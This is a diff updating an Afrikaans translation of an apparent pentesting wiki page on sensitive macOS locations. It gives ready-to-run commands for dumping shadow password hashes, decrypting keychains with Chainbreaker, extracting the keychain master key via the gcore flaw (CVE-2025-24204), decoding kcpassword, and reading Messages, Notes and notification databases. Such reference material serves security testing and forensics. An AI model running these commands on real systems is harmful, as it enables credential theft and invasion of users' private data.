@@ -1,32 +1,32 @@
-# macOS Sensitive Locations & Interesting Daemons
+# <span class="translation-source-anchor" id="macos-sensitive-locations--interesting-daemons"></span>macOS-sensitiewe liggings en interessante daemons
 
 {{#include ../../../banners/hacktricks-training.md}}
 
 
-## Wagwoorde
+## <span class="translation-source-anchor" id="passwords"></span>Wagwoorde
 
-### Shadow Passwords
+### <span class="translation-source-anchor" id="shadow-passwords"></span>Skaduwagwoorde
 
-Shadow password word saam met die gebruiker se konfigurasie gestoor in plists wat in **`/var/db/dslocal/nodes/Default/users/`** geleë is.\
-Die volgende one-liner kan gebruik word om **al die inligting oor die gebruikers** (insluitend hash-inligting) te dump:
+Die skaduwagwoord word saam met die gebruiker se konfigurasie gestoor in plist-lêers in **`/var/db/dslocal/nodes/Default/users/`**.\
+Die volgende eenreël-opdrag kan gebruik word om **al die inligting oor gebruikers** (insluitend hash-inligting) uit te voer:
 
 ```bash
 for l in /var/db/dslocal/nodes/Default/users/*; do if [ -r "$l" ];then echo "$l"; defaults read "$l"; fi; done
 ```
 
-[**Skripte soos hierdie een**](https://gist.github.com/teddziuba/3ff08bdda120d1f7822f3baf52e606c2) of [**hierdie een**](https://github.com/octomagon/davegrohl.git) kan gebruik word om die hash na **hashcat** **formaat** om te skakel.
+[**Skripte soos hierdie**](https://gist.github.com/teddziuba/3ff08bdda120d1f7822f3baf52e606c2) of [**hierdie een**](https://github.com/octomagon/davegrohl.git) kan gebruik word om die hash na **hashcat** -**formaat** om te skakel.
 
-’n Alternatiewe one-liner wat creds van alle nie-diensrekeninge in hashcat-formaat `-m 7100` sal dump (macOS PBKDF2-SHA512):
+Nog ’n eenreël-opdrag wat die aanmeldbesonderhede van alle nie-diensrekeninge in hashcat-formaat `-m 7100` (macOS PBKDF2-SHA512) sal uitvoer:
 
 ```bash
 sudo bash -c 'for i in $(find /var/db/dslocal/nodes/Default/users -type f -regex "[^_]*"); do plutil -extract name.0 raw $i | awk "{printf \$0\":\$ml\$\"}"; for j in {iterations,salt,entropy}; do l=$(k=$(plutil -extract ShadowHashData.0 raw $i) && base64 -d <<< $k | plutil -extract SALTED-SHA512-PBKDF2.$j raw -); if [[ $j == iterations ]]; then echo -n $l; else base64 -d <<< $l | xxd -p -c 0 | awk "{printf \"$\"\$0}"; fi; done; echo ""; done'
 ```
 
-Nog ’n manier om ’n gebruiker se `ShadowHashData` te bekom, is deur `dscl` te gebruik: `` sudo dscl . -read /Users/`whoami` ShadowHashData ``
+Nog ’n manier om ’n gebruiker se `ShadowHashData` te verkry, is deur `dscl` te gebruik: `` sudo dscl . -read /Users/`whoami` ShadowHashData ``
 
-#### Skakel gekopieerde ShadowHashData op Linux om
+#### <span class="translation-source-anchor" id="convert-copied-shadowhashdata-on-linux"></span>Skakel gekopieerde ShadowHashData op Linux om
 
-As die eienskap na ’n Linux-cracking-gasheer gekopieer is, stoor **slegs die heksadesimale grepe** (nie die `ShadowHashData:`-etiket nie) in `shadowhash.hex`. Op Ubuntu skakel `libplist-utils` die gedekodeerde binêre plist na leesbare XML om sonder macOS se `plutil`.<sup>[[5]](#references)</sup>
+As die kenmerk na ’n Linux-kraakgasheer gekopieer is, stoor **slegs die heksadesimale grepe daarvan** (nie die `ShadowHashData:`-etiket nie) in `shadowhash.hex`. Op Ubuntu skakel `libplist-utils` die gedekodeerde binêre plist om na leesbare XML, sonder macOS se `plutil`.<sup>[[5]](#references)</sup>
 
 ```bash
 sudo apt install libplist-utils
@@ -34,7 +34,7 @@ xxd -r -p shadowhash.hex > shadowhash.bplist
 plistutil -i shadowhash.bplist -o shadowhash.xml -f xml1
 ```
 
-Gebruik in die XML `iterations` en die base64-waardes van `salt` en `entropy` uit **`SALTED-SHA512-PBKDF2`**, nie die afsonderlike SRP-verifieerder nie. Stel `salt_b64` en `entropy_b64` op die inhoud van hul onderskeie XML-`<data>`-elemente. Dekodeer dit na hex en vorm een reël soos `$ml$<iterations>$<salt_hex>$<entropy_hex>` vir Hashcat-modus `7100`. Dit is vanlyn raaiwerk ná bevoorregte verkryging van die hash, nie ’n metode vir initial-access of privilege-escalation nie.<sup>[[5]](#references)[[6]](#references)</sup>
+Gebruik in die XML `iterations` en die base64-`salt` en `entropy` van **`SALTED-SHA512-PBKDF2`**, nie die afsonderlike SRP-verifieerder nie. Stel `salt_b64` en `entropy_b64` op hul onderskeie XML-`<data>`inhoude. Dekodeer hulle na heksadesimaal en vorm een reël soos `$ml$<iterations>$<salt_hex>$<entropy_hex>` vir Hashcat-modus `7100`. Dit is vanlyn raaiwerk nadat ’n bevoorregte hash verkry is, nie ’n metode vir aanvanklike toegang of voorregte-eskalasie nie.<sup>[[5]](#references)[[6]](#references)</sup>
 
 ```bash
 printf '%s' "$salt_b64" | base64 -d | xxd -p -c 2000
@@ -43,11 +43,11 @@ printf '%s' "$entropy_b64" | base64 -d | xxd -p -c 2000
 
 ### /etc/master.passwd
 
-Hierdie lêer word **slegs gebruik** wanneer die stelsel in **enkelgebruikermodus** loop (dus nie baie gereeld nie).
+Hierdie lêer word **slegs gebruik** wanneer die stelsel-ID in **enkelgebruikermodus** loop (dus nie baie gereeld nie).
 
-### Keychain Dump
+### <span class="translation-source-anchor" id="keychain-dump"></span>Sleutelhangerstorting
 
-Let daarop dat wanneer die security-binêre gebruik word om die wagwoorde in gedekripteerde vorm te **dump**, verskeie aanwysings die gebruiker sal vra om hierdie bewerking toe te laat.
+Let daarop dat wanneer die security-binêre lêer gebruik word om **die gedekripteerde wagwoorde uit te voer**, verskeie aanporboodskappe die gebruiker sal vra om hierdie bewerking toe te laat.
 
 ```bash
 #security
@@ -58,54 +58,54 @@ security dump-keychain | grep -A 5 "keychain" | grep -v "version" #List keychain
 security dump-keychain -d #Dump all the info, included secrets (the user will be asked for his password, even if root)
 ```
 
-Op moderne macOS is die interessantste ondersteunende bergings gewoonlik **`~/Library/Keychains/login.keychain-db`** en **`/Library/Keychains/System.keychain`**. Dit is SQLite-backed lêers, maar toegang tot plaintext word steeds deur **`securityd`** bemiddel: as jy die rou DB steel, kry jy hoofsaaklik metadata en geënkripteerde blobs, tensy jy ook die gebruiker se wagwoord, `SystemKey` of ’n master key in die geheue herwin.<sup>[[2]](#references)</sup>
+Op moderne macOS is die interessantste ondersteunende bergings gewoonlik **`~/Library/Keychains/login.keychain-db`** en **`/Library/Keychains/System.keychain`**. Dit is lêers wat deur SQLite ondersteun word, maar toegang tot gewone teks word steeds deur **`securityd`** bemiddel: diefstal van die rou DB gee jou hoofsaaklik metadata en geënkripteerde blobs, tensy jy ook die gebruiker se wagwoord, `SystemKey` of ’n hoofsleutel in die geheue herwin.<sup>[[2]](#references)</sup>
 
 ### [Keychaindump](https://github.com/juuso/keychaindump)
 
 > [!CAUTION]
-> Gebaseer op hierdie kommentaar [juuso/keychaindump#10 (comment)](https://github.com/juuso/keychaindump/issues/10#issuecomment-751218760), lyk dit of hierdie nutsgoed nie meer in Big Sur werk nie.
+> Op grond van hierdie opmerking [juuso/keychaindump#10 (opmerking)](https://github.com/juuso/keychaindump/issues/10#issuecomment-751218760) lyk dit of hierdie nutsmiddels nie meer in Big Sur werk nie.
 
-### Keychaindump-oorsig
+### <span class="translation-source-anchor" id="keychaindump-overview"></span>Oorsig van Keychaindump
 
-’n Nutsmiddel met die naam **keychaindump** is ontwikkel om wagwoorde uit macOS-keychains te onttrek, maar dit het beperkings op nuwer macOS-weergawes soos Big Sur, soos aangedui in ’n [bespreking](https://github.com/juuso/keychaindump/issues/10#issuecomment-751218760). Die gebruik van **keychaindump** vereis dat die aanvaller toegang verkry en voorregte eskaleer tot **root**. Die nutsmiddel buit die feit uit dat die keychain by verstek ontsluit word wanneer die gebruiker aanmeld, sodat toepassings toegang daartoe kan kry sonder om die gebruiker se wagwoord herhaaldelik te vereis. As ’n gebruiker egter kies om sy of haar keychain ná elke gebruik te sluit, is **keychaindump** ondoeltreffend.
+’n Nutsmiddel met die naam **keychaindump** is ontwikkel om wagwoorde uit macOS-sleutelhangers te onttrek, maar dit het beperkings op nuwer macOS-weergawes soos Big Sur, soos in ’n [bespreking](https://github.com/juuso/keychaindump/issues/10#issuecomment-751218760) aangedui. Die gebruik van **keychaindump** vereis dat die aanvaller toegang verkry en voorregte tot **root** eskaleer. Die instrument buit die feit uit dat die sleutelhouer by verstek ontsluit word wanneer die gebruiker aanmeld, vir gerief, sodat toepassings toegang daartoe kan verkry sonder om die gebruiker se wagwoord herhaaldelik te vereis. As ’n gebruiker egter kies om hul sleutelhouer ná elke gebruik te sluit, word **keychaindump** ondoeltreffend.
 
-**Keychaindump** werk deur ’n spesifieke proses genaamd **securityd** te teiken, wat Apple beskryf as ’n daemon vir magtiging en kriptografiese bewerkings, en wat noodsaaklik is vir toegang tot die keychain. Die onttrekkingsproses behels die identifisering van ’n **Master Key** wat van die gebruiker se aanmeldwagwoord afgelei is. Hierdie sleutel is noodsaaklik om die keychain-lêer te lees. Om die **Master Key** op te spoor, skandeer **keychaindump** die geheue-heap van **securityd** met die `vmmap`-opdrag en soek na moontlike sleutels in areas wat as `MALLOC_TINY` gemerk is. Die volgende opdrag word gebruik om hierdie geheue-liggings te ondersoek:
+**Keychaindump** werk deur ’n spesifieke proses genaamd **securityd** te teiken, wat Apple beskryf as ’n daemon vir magtigings- en kriptografiese bewerkings, en wat noodsaaklik is om toegang tot die sleutelhouer te verkry. Die onttrekkingsproses behels die identifisering van ’n **Master Key** wat van die gebruiker se aanmeldwagwoord afgelei is. Hierdie sleutel is noodsaaklik om die sleutelhouerlêer te lees. Om die **Master Key** op te spoor, skandeer **keychaindump** die geheuehoop van **securityd** met die `vmmap`-opdrag en soek na moontlike sleutels in gebiede wat as `MALLOC_TINY` gemerk is. Die volgende opdrag word gebruik om hierdie geheue-liggings te ondersoek:
 
 ```bash
 sudo vmmap <securityd PID> | grep MALLOC_TINY
 ```
 
-Nadat potensiële master keys geïdentifiseer is, soek **keychaindump** deur die heaps na ’n spesifieke patroon (`0x0000000000000018`) wat ’n kandidaat vir die master key aandui. Verdere stappe, insluitend deobfuscation, is nodig om hierdie key te gebruik, soos in **keychaindump** se bronkode uiteengesit word. Ontleders wat op hierdie gebied fokus, moet daarop let dat die kritieke data vir die dekripsie van die keychain in die geheue van die **securityd**-proses gestoor word. ’n Voorbeeldopdrag om **keychaindump** uit te voer, is:
+Nadat moontlike hoofsleutels geïdentifiseer is, soek **keychaindump** deur die geheuehope na ’n spesifieke patroon (`0x0000000000000018`) wat op ’n kandidaat vir die hoofsleutel dui. Verdere stappe, insluitend deobfuskering, is nodig om hierdie sleutel te gebruik, soos in **keychaindump** se bronkode uiteengesit word. Ontleders wat op hierdie gebied fokus, moet daarop let dat die deurslaggewende data vir die dekripsie van die sleutelhouer in die geheue van die **securityd** -proses gestoor word. ’n Voorbeeld van ’n opdrag om **keychaindump** uit te voer, is:
 
 ```bash
 sudo ./keychaindump
 ```
 
-### chainbreaker
+### <span class="translation-source-anchor" id="chainbreaker"></span>kettingbreker
 
-[**Chainbreaker**](https://github.com/n0fate/chainbreaker) kan die volgende tipes inligting op ’n forensies betroubare manier uit ’n macOS-keychain onttrek:
+[**Chainbreaker**](https://github.com/n0fate/chainbreaker) kan die volgende soorte inligting op ’n forensies betroubare wyse uit ’n macOS-sleutelhouer onttrek:
 
-- Gehashte keychain-wagwoord, geskik om met [hashcat](https://hashcat.net/hashcat/) of [John the Ripper](https://www.openwall.com/john/) te kraak
-- Internet-wagwoorde
+- Gehakte sleutelhouerwagwoord, geskik om met [hashcat](https://hashcat.net/hashcat/) of [John the Ripper](https://www.openwall.com/john/) te kraak
+- Internetwagwoorde
 - Generiese wagwoorde
 - Private sleutels
 - Publieke sleutels
 - X509-sertifikate
-- Secure Notes
+- Veilige notas
 - Appleshare-wagwoorde
 
-As die keychain-ontsluitwagwoord, ’n meestersleutel wat met [volafox](https://github.com/n0fate/volafox) of [volatility](https://github.com/volatilityfoundation/volatility) verkry is, of ’n ontsluitlêer soos SystemKey gegee word, sal Chainbreaker ook wagwoorde in gewone teks verskaf.
+As die wagwoord waarmee die sleutelhouer ontsluit word, ’n hoofsleutel verkry met [volafox](https://github.com/n0fate/volafox) of [volatility](https://github.com/volatilityfoundation/volatility), of ’n ontsluitlêer soos SystemKey gegee word, sal Chainbreaker ook wagwoorde in gewone teks verskaf.
 
-Sonder een van hierdie metodes om die Keychain te ontsluit, sal Chainbreaker alle ander beskikbare inligting vertoon.
+Sonder een van hierdie metodes om die sleutelhouer te ontsluit, sal Chainbreaker alle ander beskikbare inligting vertoon.
 
-#### **Stort keychain-sleutels**
+#### <span class="translation-source-anchor" id="dump-keychain-keys"></span>**Sleutelhouersleutels stort**
 
 ```bash
 #Dump all keys of the keychain (without the passwords)
 python2.7 chainbreaker.py --dump-all /Library/Keychains/System.keychain
 ```
 
-#### **Dump keychain-sleutels (met wagwoorde) met SystemKey**
+#### <span class="translation-source-anchor" id="dump-keychain-keys-with-passwords-with-systemkey"></span>**Sleutelhouersleutels met wagwoorde stort met SystemKey**
 
 ```bash
 # First, get the keychain decryption key
@@ -115,7 +115,7 @@ hexdump -s 8 -n 24 -e '1/1 "%.2x"' /var/db/SystemKey && echo
 python2.7 chainbreaker.py --dump-all --key 0293847570022761234562947e0bcd5bc04d196ad2345697 /Library/Keychains/System.keychain
 ```
 
-#### **Dump keychain-sleutels (met wagwoorde) deur die hash te kraak**
+#### <span class="translation-source-anchor" id="dump-keychain-keys-with-passwords-cracking-the-hash"></span>**Sleutelhouersleutels met wagwoorde stort deur die hash te kraak**
 
 ```bash
 # Get the keychain hash
@@ -126,9 +126,9 @@ hashcat.exe -m 23100 --keep-guessing hashes.txt dictionary.txt
 python2.7 chainbreaker.py --dump-all --key 0293847570022761234562947e0bcd5bc04d196ad2345697 /Library/Keychains/System.keychain
 ```
 
-#### **Dump keychain-sleutels (met wagwoorde) met memory dump**
+#### <span class="translation-source-anchor" id="dump-keychain-keys-with-passwords-with-memory-dump"></span>**Stort sleutelkettingsleutels (met wagwoorde) met ’n geheuestorting**
 
-[Volg hierdie stappe](../index.html#dumping-memory-with-osxpmem) om ’n **memory dump** uit te voer.
+[Volg hierdie stappe](../index.html#dumping-memory-with-osxpmem) om ’n **geheuestorting** uit te voer
 
 ```bash
 #Use volafox (https://github.com/n0fate/volafox) to extract possible keychain passwords
@@ -139,20 +139,20 @@ python vol.py -i ~/Desktop/show/macosxml.mem -o keychaindump
 python2.7 chainbreaker.py --dump-all --key 0293847570022761234562947e0bcd5bc04d196ad2345697 /Library/Keychains/System.keychain
 ```
 
-#### **Dump keychain-sleutels (met wagwoorde) met die gebruiker se wagwoord**
+#### <span class="translation-source-anchor" id="dump-keychain-keys-with-passwords-using-users-password"></span>**Stort sleutelkettingsleutels (met wagwoorde) met die gebruiker se wagwoord**
 
-As jy die gebruiker se wagwoord ken, kan jy dit gebruik om keychains wat aan die gebruiker behoort te dump en te dekripteer.
+As jy die gebruiker se wagwoord ken, kan jy dit gebruik om **sleutelkettings wat aan die gebruiker behoort, te stort en te dekripteer**.
 
 ```bash
 #Prompt to ask for the password
 python2.7 chainbreaker.py --dump-all --password-prompt /Users/<username>/Library/Keychains/login.keychain-db
 ```
 
-### Keychain master key via `gcore` entitlement (CVE-2025-24204)
+### <span class="translation-source-anchor" id="keychain-master-key-via-gcore-entitlement-cve-2025-24204"></span>Sleutelkettinghoofsleutel via die `gcore`-regte (CVE-2025-24204)
 
-macOS 15.0 (Sequoia) is met `/usr/bin/gcore` wat die **`com.apple.system-task-ports.read`** entitlement bevat, vrygestel. Dit het beteken dat enige plaaslike admin (of kwaadwillige ondertekende app) **enige prosesgeheue kon dump, selfs wanneer SIP/TCC afgedwing is**. Deur `securityd` te dump, word die **Keychain master key** in clear uitgelek, en kan jy `login.keychain-db` sonder die gebruiker se wagwoord dekripteer.<sup>[[1]](#references)</sup>
+macOS 15.0 (Sequoia) is vrygestel met `/usr/bin/gcore` met die **`com.apple.system-task-ports.read`** -regte, sodat enige plaaslike administrateur (of kwaadwillige ondertekende toepassing) **enige prosesgeheue kon stort, selfs met SIP/TCC afgedwing**. As jy `securityd` stort, lek die **sleutelkettinghoofsleutel** in skoonteks uit en kan jy `login.keychain-db` dekripteer sonder die gebruiker se wagwoord.<sup>[[1]](#references)</sup>
 
-**Vinnige reproduksie op kwesbare builds (15.0–15.2):**
+**Vinnige demonstrasie op kwesbare bouweergawes (15.0–15.2):**
 
 ```bash
 sudo pgrep securityd        # usually a single PID
@@ -166,18 +166,18 @@ with open('/tmp/securityd.'+sys.argv[1],'rb') as f:
         if b'SALTED-SHA512-PBKDF2' in c: print(c.hex()); break
 PY $(pgrep securityd)
 ```
-Voer die onttrekte heks-sleutel aan Chainbreaker (`--key <hex>`) om die login-sleutelbos te dekripteer. Apple het die entitlement in **macOS 15.3+** verwyder, so dit werk net op ongepatchte Sequoia-bouweergawes of stelsels wat die kwesbare binary behou het.
+Voer die onttrekte heksadesimale sleutel aan Chainbreaker (`--key <hex>`) om die aanmeldsleutelketting te dekripteer. Apple het die regte in **macOS 15.3+** verwyder, dus werk dit slegs op ongepatchte Sequoia-bouweergawes of stelsels wat die kwesbare binêre lêer behou het.
 
 ### kcpassword
 
-Die **kcpassword**-lêer bevat die **gebruiker se login-wagwoord**, maar slegs as die stelseleienaar **outomatiese login geaktiveer het**. Die gebruiker sal dus outomaties aangemeld word sonder om vir ’n wagwoord gevra te word (wat nie baie veilig is nie).
+Die **kcpassword** -lêer bevat die **gebruiker se aanmeldwagwoord**, maar slegs as die stelseleienaar **outomatiese aanmelding geaktiveer het**. Die gebruiker sal dus outomaties aangemeld word sonder om vir ’n wagwoord gevra te word (wat nie baie veilig is nie).
 
-Die wagwoord word in die lêer **`/etc/kcpassword`** gestoor, XORed met die sleutel **`0x7D 0x89 0x52 0x23 0xD2 0xBC 0xDD 0xEA 0xA3 0xB9 0x1F`**. As die gebruiker se wagwoord langer as die sleutel is, word die sleutel hergebruik.\
-Dit maak die wagwoord redelik maklik om te herwin, byvoorbeeld met scripts soos [**hierdie een**](https://gist.github.com/opshope/32f65875d45215c3677d).
+Die wagwoord word in die lêer **`/etc/kcpassword`** gestoor, ge-XOR met die sleutel **`0x7D 0x89 0x52 0x23 0xD2 0xBC 0xDD 0xEA 0xA3 0xB9 0x1F`**. As die gebruiker se wagwoord langer as die sleutel is, word die sleutel hergebruik.\
+Dit maak die wagwoord redelik maklik om te herwin, byvoorbeeld met skrifte soos [**hierdie een**](https://gist.github.com/opshope/32f65875d45215c3677d).
 
-## Interessante inligting in databasisse
+## <span class="translation-source-anchor" id="interesting-information-in-databases"></span>Interessante inligting in databasisse
 
-### Messages
+### <span class="translation-source-anchor" id="messages"></span>Boodskappe
 
 ```bash
 sqlite3 $HOME/Library/Messages/chat.db .tables
@@ -187,11 +187,11 @@ sqlite3 $HOME/Library/Messages/chat.db 'select * from deleted_messages'
 sqlite3 $HOME/Suggestions/snippets.db 'select * from emailSnippets'
 ```
 
-### Kennisgewings
+### <span class="translation-source-anchor" id="notifications"></span>Kennisgewings
 
-Voor **Sequoia** kan jy die Notification Center-winkel gewoonlik vind by **`$(getconf DARWIN_USER_DIR)/com.apple.notificationcenter/db2/db`**. In **Sequoia+** het Apple dit na die TCC-beskermde groepcontainer **`$HOME/Library/Group Containers/group.com.apple.usernoted/db2/db`** verskuif.
+Voor **Sequoia** kan jy die Kennisgewingsentrum se databasis gewoonlik in **`$(getconf DARWIN_USER_DIR)/com.apple.notificationcenter/db2/db`** vind. In **Sequoia+** het Apple dit na die TCC-beskermde groephouer **`$HOME/Library/Group Containers/group.com.apple.usernoted/db2/db`** verskuif.
 
-Die meeste interessante inligting word in **blob**-kolomme gestoor, dus sal jy daardie inhoud moet onttrek en na iets mensleesbaars omskakel (`plutil -p -`, `strings` of ’n klein parser). Vinnige triage-voorbeelde:
+Die meeste interessante inligting word in **blob** -kolomme gestoor, dus moet jy die inhoud onttrek en omskakel na iets wat mense kan lees (`plutil -p -`, `strings` of ’n klein ontleder). Vinnige triage-voorbeelde:
 
 ```bash
 # Legacy location (older releases / affected builds)
@@ -203,15 +203,15 @@ sqlite3 "$DA/com.apple.notificationcenter/db2/db"   "select hex(data) from recor
 sqlite3 "$HOME/Library/Group Containers/group.com.apple.usernoted/db2/db"   "select app_identifier, presented, datetime(delivered_date+978307200,'unixepoch'), hex(data) from record order by delivered_date desc limit 5;"
 ```
 
-#### Onlangse privaatheidskwessies (NotificationCenter DB)
+#### <span class="translation-source-anchor" id="recent-privacy-issues-notificationcenter-db"></span>Onlangse privaatheidskwessies (NotificationCenter-databasis)
 
-- In macOS **14.7–15.1** het Apple banierinhoud in die SQLite-lêer `db2/db` gestoor sonder behoorlike redaksie. CVE's **CVE-2024-44292/44293/40838/54504** het enige plaaslike gebruiker toegelaat om ander gebruikers se kennisgewingteks te lees deur bloot die DB oop te maak (geen TCC-aanvraag nie).<sup>[[3]](#references)</sup>
-- Apple het dit versag deur die DB na `group.com.apple.usernoted` te verskuif en dit op nuwer Sequoia-weergawes met TCC te beskerm. Op huidige stelsels het jy dus gewoonlik die regte gebruikerskonteks of 'n TCC-omseiling nodig om dit te lees.<sup>[[4]](#references)</sup>
-- Op ouer eindpunte, kopieer die lêers `db`, `db-wal` en `db-shm` saam voordat jy opdateer of herlaai as jy die artefakte wil behou.
+- In macOS **14.7–15.1** het Apple banierinhoud in die SQLite-databasis `db2/db` gestoor sonder behoorlike redigering. CVE’s **CVE-2024-44292/44293/40838/54504** het enige plaaslike gebruiker toegelaat om ander gebruikers se kennisgewingteks te lees deur bloot die databasis oop te maak (geen TCC-versoek nie).<sup>[[3]](#references)</sup>
+- Apple het dit versag deur die databasis na `group.com.apple.usernoted` te skuif en dit op nuwer Sequoia-bouweergawes met TCC te beskerm. Op huidige stelsels het jy dus gewoonlik die regte gebruikerskonteks of ’n TCC-omseiling nodig om dit te lees.<sup>[[4]](#references)</sup>
+- Op verouderde eindpunte, kopieer die lêers `db`, `db-wal` en `db-shm` saam voordat jy opdateer of herlaai as jy die artefakte wil behou.
 
-### Notas
+### <span class="translation-source-anchor" id="notes"></span>Notas
 
-Die gebruiker se **notas** kan gevind word in `~/Library/Group Containers/group.com.apple.notes/NoteStore.sqlite`
+Die gebruikers se **notas** kan gevind word in `~/Library/Group Containers/group.com.apple.notes/NoteStore.sqlite`
 
 ```bash
 sqlite3 ~/Library/Group\ Containers/group.com.apple.notes/NoteStore.sqlite .tables
@@ -220,33 +220,33 @@ sqlite3 ~/Library/Group\ Containers/group.com.apple.notes/NoteStore.sqlite .tabl
 for i in $(sqlite3 ~/Library/Group\ Containers/group.com.apple.notes/NoteStore.sqlite "select Z_PK from ZICNOTEDATA;"); do sqlite3 ~/Library/Group\ Containers/group.com.apple.notes/NoteStore.sqlite "select writefile('body1.gz.z', ZDATA) from ZICNOTEDATA where Z_PK = '$i';"; zcat body1.gz.z ; done
 ```
 
-As die eenreël-opdrag hierbo te veel geraas veroorsaak, voer `ZICNOTEDATA.ZDATA` uit, dekomprimeer dit met gunzip en ontleed die protobuf: dit is gewoonlik betroubaarder as om `strings` direk op die SQLite-lêer uit te voer.
+As die eenreël-opdrag hierbo te veel geraas oplewer, voer `ZICNOTEDATA.ZDATA` uit, dekomprimeer dit met gunzip en ontleed die protobuf: dit is gewoonlik betroubaarder as om `strings` direk op die SQLite-lêer uit te voer.
 
-### Agtergrondtake / Aanmelditems
+### <span class="translation-source-anchor" id="background-tasks--login-items"></span>Agtergrondtake / Aanmelditems
 
-Sedert **Ventura** word gebruiker-goedgekeurde aanmelditems en verskeie agtergrondtake nagespoor in **BTM**-winkels, soos **`~/Library/Application Support/com.apple.backgroundtaskmanagementagent/backgrounditems.btm`** en die weergawebeheerde stelselkas **`/private/var/db/com.apple.backgroundtaskmanagement/BackgroundItems-v<xx>.btm`**.
+Sedert **Ventura** word gebruikergoedgekeurde aanmelditems en verskeie agtergrondtake in **BTM** -bergings soos **`~/Library/Application Support/com.apple.backgroundtaskmanagementagent/backgrounditems.btm`** en die weergawespesifieke stelselkas **`/private/var/db/com.apple.backgroundtaskmanagement/BackgroundItems-v<xx>.btm`** nagespoor.
 
-Hierdie lêers is nuttig om vinnig persistence, hulpgereedskap en sommige MDM-bestuurde agtergronditems te identifiseer:
+Hierdie lêers is nuttig om volharding, hulptoepassings en sommige MDM-bestuurde agtergronditems vinnig te identifiseer:
 
 ```bash
 plutil -p ~/Library/Application\ Support/com.apple.backgroundtaskmanagementagent/backgrounditems.btm | head -100
 sfltool dumpbtm
 ```
 
-Vir die persistence-hoek en BTM-internals, kyk na [die bladsy oor outomatiese begin-liggings](../../macos-auto-start-locations.md#login-items) en [die notas oor Background Tasks Management](../macos-security-protections/README.md#background-tasks-management).
+Vir die volhardingsaspek en BTM-internals, raadpleeg [die bladsy oor outomatiese beginliggings](../../macos-auto-start-locations.md#login-items) en [die notas oor agtergrondtaakbestuur](../macos-security-protections/README.md#background-tasks-management).
 
-## Voorkeure
+## <span class="translation-source-anchor" id="preferences"></span>Voorkeure
 
 In macOS-toepassings is voorkeure in **`$HOME/Library/Preferences`** geleë, en in iOS is dit in `/var/mobile/Containers/Data/Application/<UUID>/Library/Preferences`.
 
-In macOS kan die CLI-instrument **`defaults`** gebruik word om die **Preferences-lêer te wysig**.
+In macOS kan die CLI-nutsding **`defaults`** gebruik word om die **voorkeurlêer te wysig**.
 
-**`/usr/sbin/cfprefsd`** bied die XPC-dienste `com.apple.cfprefsd.daemon` en `com.apple.cfprefsd.agent` aan, en kan opgeroep word om aksies soos die wysiging van voorkeure uit te voer.
+**`/usr/sbin/cfprefsd`** verskaf die XPC-dienste `com.apple.cfprefsd.daemon` en `com.apple.cfprefsd.agent` en kan aangeroep word om handelinge soos die wysiging van voorkeure uit te voer.
 
 ## OpenDirectory permissions.plist
 
 Die lêer `/System/Library/OpenDirectory/permissions.plist` bevat toestemmings wat op noduskenmerke toegepas word en word deur SIP beskerm.\
-Hierdie lêer verleen toestemmings aan spesifieke gebruikers volgens UUID (en nie uid nie), sodat hulle toegang tot spesifieke sensitiewe inligting soos `ShadowHashData`, `HeimdalSRPKey` en `KerberosKeys` kan verkry, onder andere:
+Hierdie lêer verleen toestemmings aan spesifieke gebruikers volgens UUID (en nie uid nie), sodat hulle toegang tot spesifieke sensitiewe inligting soos `ShadowHashData`, `HeimdalSRPKey` en `KerberosKeys` kan kry, onder andere:
 
 ```xml
 [...]
@@ -281,15 +281,15 @@ Hierdie lêer verleen toestemmings aan spesifieke gebruikers volgens UUID (en ni
 [...]
 ```
 
-## Stelselkennisgewings
+## <span class="translation-source-anchor" id="system-notifications"></span>Stelselkennisgewings
 
-### Darwin-kennisgewings
+### <span class="translation-source-anchor" id="darwin-notifications"></span>Darwin-kennisgewings
 
-Die hoofdemon vir kennisgewings is **`/usr/sbin/notifyd`**. Om kennisgewings te ontvang, moet kliënte deur die `com.apple.system.notification_center` Mach-poort registreer (kontroleer dit met `sudo lsmp -p <pid notifyd>`). Die demoon kan met die lêer `/etc/notify.conf` gekonfigureer word.
+Die hoofdemon vir kennisgewings is **`/usr/sbin/notifyd`**. Om kennisgewings te ontvang, moet kliënte deur die `com.apple.system.notification_center`-Mach-poort registreer (kyk daarna met `sudo lsmp -p <pid notifyd>`). Die demon kan met die lêer `/etc/notify.conf` opgestel word.
 
-Die name wat vir kennisgewings gebruik word, is unieke omgekeerde DNS-notasies. Wanneer ’n kennisgewing na een van hulle gestuur word, ontvang die kliënt(e) wat aangedui het dat hulle dit kan hanteer, dit.
+Die name wat vir kennisgewings gebruik word, is unieke omgekeerde DNS-notasies. Wanneer ’n kennisgewing aan een daarvan gestuur word, ontvang die kliënt(e) wat aangedui het dat hulle dit kan hanteer, dit.
 
-Dit is moontlik om die huidige status te stort (en al die name te sien) deur die sein SIGUSR2 na die notifyd-proses te stuur en die gegenereerde lêer te lees: `/var/run/notifyd_<pid>.status`:
+Dit is moontlik om die huidige status uit te voer (en al die name te sien) deur die sein SIGUSR2 aan die notifyd-proses te stuur en die gegenereerde lêer te lees: `/var/run/notifyd_<pid>.status`:
 
 ```bash
 ps -ef | grep -i notifyd
@@ -307,44 +307,44 @@ pid: 94379   memory 5   plain 0   port 0   file 0   signal 0   event 0   common 
 [...]
 ```
 
-### Distributed Notification Center
+### <span class="translation-source-anchor" id="distributed-notification-center"></span>Verspreide kennisgewingsentrum
 
-Die **Distributed Notification Center**, waarvan die hoofbinêre lêer **`/usr/sbin/distnoted`** is, is nog ’n manier om kennisgewings te stuur. Dit stel sommige XPC-dienste bloot en voer ’n paar kontroles uit om kliënte te probeer verifieer.
+Die **Verspreide kennisgewingsentrum** , waarvan die hoofbinêre lêer **`/usr/sbin/distnoted`** is, is ’n ander manier om kennisgewings te stuur. Dit stel sommige XPC-dienste beskikbaar en voer kontroles uit om kliënte te probeer verifieer.
 
-### Apple Push Notifications (APN)
+### <span class="translation-source-anchor" id="apple-push-notifications-apn"></span>Apple-stootkennisgewings (APN)
 
-In hierdie geval kan toepassings vir **topics** registreer. Die kliënt genereer ’n token deur met Apple se bedieners via **`apsd`** te kommunikeer.\
-Verskaffers het ook ’n token gegenereer en kan met Apple se bedieners koppel om boodskappe aan die kliënte te stuur. **`apsd`** ontvang hierdie boodskappe plaaslik en stuur die kennisgewing aan die toepassing oor wat daarvoor wag.
+In hierdie geval kan toepassings vir **onderwerpe** registreer. Die kliënt genereer ’n teken deur via **`apsd`** met Apple se bedieners kontak te maak.\
+Dan sal verskaffers ook ’n token genereer en met Apple se bedieners kan koppel om boodskappe aan die kliënte te stuur. Hierdie boodskappe sal plaaslik deur **`apsd`** ontvang word, wat die kennisgewing sal aanstuur na die toepassing wat daarvoor wag.
 
